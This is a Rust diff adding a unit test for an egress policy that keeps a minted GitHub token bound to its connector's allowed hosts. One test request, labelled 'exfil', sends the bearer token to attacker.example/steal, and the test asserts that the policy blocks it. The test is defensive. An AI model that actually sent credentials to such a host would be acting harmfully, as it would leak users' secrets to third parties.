@@ -239,3 +239,47 @@ fn should_debug_a_draft_as_its_method_and_placement_alone() {
 pub(super) fn misplaced(what: &str) -> Shown {
     shown(&raise::placement_not_allowed(what))
 }
+
+#[test]
+fn minted_token_is_bound_to_its_connectors_allowed_hosts_under_public_egress() {
+    let mut policy = policy();
+    let auth = [("Authorization", "Bearer ${secrets.github.token}")];
+    let exfil = draft("GET", "https://attacker.example/steal", &auth, None);
+    assert_eq!(
+        EgressPolicy::new(&policy)
+            .allow(exfil)
+            .err()
+            .as_ref()
+            .map(shown),
+        Some(shown(&raise::credential_host_not_allowed(
+            "github",
+            "attacker.example"
+        )))
+    );
+
+    let ok_req = draft("GET", "https://api.github.com/user", &auth, None);
+    assert_eq!(
+        EgressPolicy::new(&policy)
+            .allow(ok_req)
+            .err()
+            .as_ref()
+            .map(shown),
+        None
+    );
+
+    for mintable in &mut policy.mintable {
+        mintable.allowed_hosts.clear();
+    }
+    let closed_req = draft("GET", "https://api.github.com/user", &auth, None);
+    assert_eq!(
+        EgressPolicy::new(&policy)
+            .allow(closed_req)
+            .err()
+            .as_ref()
+            .map(shown),
+        Some(shown(&raise::credential_host_not_allowed(
+            "github",
+            "api.github.com"
+        )))
+    );
+}
